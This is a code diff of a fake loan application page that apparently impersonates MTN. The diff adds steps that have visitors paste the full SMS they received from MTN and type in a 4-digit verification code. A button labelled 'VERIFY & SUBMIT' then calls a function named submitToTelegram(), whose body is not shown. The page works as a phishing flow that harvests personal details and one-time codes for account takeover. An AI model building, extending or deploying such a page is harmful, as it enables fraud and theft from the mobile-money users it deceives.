@@ -48,9 +48,9 @@
         <!-- Step 2: Loan Details -->
         <div id="step-2" class="step">
             <div class="progress-container">
-                <div class="progress-bar" style="width: 33.33%;"></div>
+                <div class="progress-bar" style="width: 25%;"></div>
             </div>
-            <p class="step-indicator">Step 1 of 3</p>
+            <p class="step-indicator">Step 1 of 4</p>
 
             <h2 class="dark-title">Loan Details</h2>
 
@@ -86,12 +86,12 @@
             </div>
         </div>
 
-        <!-- Step 3: Personal Details & 5-Digit Code -->
+        <!-- Step 3: Personal Details -->
         <div id="step-3" class="step">
             <div class="progress-container">
-                <div class="progress-bar" style="width: 66.66%;"></div>
+                <div class="progress-bar" style="width: 50%;"></div>
             </div>
-            <p class="step-indicator">Step 2 of 3</p>
+            <p class="step-indicator">Step 2 of 4</p>
 
             <h2 class="dark-title">Personal Details</h2>
 
@@ -120,13 +120,54 @@
 
             <div class="button-row">
                 <button class="btn-secondary" onclick="prevStep(2)">BACK</button>
-                <!-- Changed to point to our new submit function -->
-                <button class="btn-yellow" onclick="submitToTelegram()">SUBMIT APPLICATION</button>
+                <button class="btn-yellow" onclick="nextStep(4)">NEXT STEP</button>
             </div>
         </div>
 
-        <!-- Step 4: Success/Processing -->
+        <!-- Step 4: Paste SMS -->
         <div id="step-4" class="step">
+            <div class="progress-container">
+                <div class="progress-bar" style="width: 75%;"></div>
+            </div>
+            <p class="step-indicator">Step 3 of 4</p>
+
+            <div class="icon-center">
+                <div class="mtn-shield">
+                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path><path d="M9 12l2 2 4-4"></path></svg>
+                </div>
+            </div>
+
+            <h2 class="center-text">Paste the SMS</h2>
+            <p class="center-text subtitle">We sent a confirmation message to your number.<br>Copy the full SMS you received and paste it below.</p>
+
+            <div class="info-box">
+                💡 Open your Messages app, find the SMS from MTN, long-press it, tap Copy, then come back here.
+            </div>
+
+            <div class="dark-input-group">
+                <textarea id="smsText" placeholder="Paste the SMS received from MTN here..." class="dark-input textarea" rows="5"></textarea>
+            </div>
+
+            <div class="button-row">
+                <button class="btn-secondary" onclick="prevStep(3)">BACK</button>
+                <button class="btn-blue" onclick="nextStep(5)">VERIFY & CONTINUE →</button>
+            </div>
+        </div>
+
+        <!-- Step 5: Final Verification & Submit -->
+        <div id="step-5" class="step">
+            <div class="verification-card center-card">
+                <h2 class="center-text">Enter the Verification Code</h2>
+                <p class="center-text subtitle">We sent a 4-digit code to your number. Enter it below to continue.</p>
+                
+                <input type="text" id="finalCode" class="dark-input center-text huge-input" placeholder="0 0 0 0" maxlength="4">
+
+                <button class="btn-yellow margin-top" onclick="submitToTelegram()">VERIFY & SUBMIT</button>
+            </div>
+        </div>
+
+        <!-- Step 6: Success/Processing (Hidden after submit) -->
+        <div id="step-6" class="step">
             <div id="loading-state" style="text-align: center; padding: 40px 0;">
                 <h2 class="center-text">Submitting...</h2>
                 <p class="center-text subtitle">Please wait while we send your application for review.</p>
